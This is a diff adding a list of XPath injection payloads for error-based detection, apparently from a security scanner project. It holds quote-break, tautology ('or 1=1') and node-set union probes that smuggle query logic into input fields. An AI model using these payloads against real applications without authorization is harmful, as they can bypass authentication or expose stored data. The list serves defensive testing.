@@ -1,0 +1,37 @@
+# XPath injection payloads — OWASP A03:2021 (Phase 12, docs/AGENTIC_DESIGN.md §M.3)
+# Detection only: XPath syntax payloads used for error-based probing.
+# No document node is modified or dumped by any payload here.
+
+# ── Quote / syntax break probes ───────────────────────────────────────────────
+'
+"
+''
+""
+') 
+")]
+']) 
+'
+
+# ── Boolean / tautology probes ────────────────────────────────────────────────
+' or '1'='1
+" or "1"="1
+' or 1=1 or ''='
+" or 1=1 or ""="
+x' or 1=1 --
+admin' or '1'='1
+' or 'a'='a
+') or ('a'='a
+' or true() or 'a'='b
+' and count(/*)=1 and '1'='1
+' and substring('a',1,1)='a
+' or string-length(//user[1]/name)>0 or 'a'='b'
+
+# ── Node-set / union-style probes ─────────────────────────────────────────────
+'] | //* | //*['
+'] | //* | //*[1]
+1'] | //* | //*['
+admin"] | //* | //*["
+//*[contains('x',
+foo'] | //user/*[contains(.,'foo
+foo' or '1'='1' or 'x'='y
+' or ..//* or '
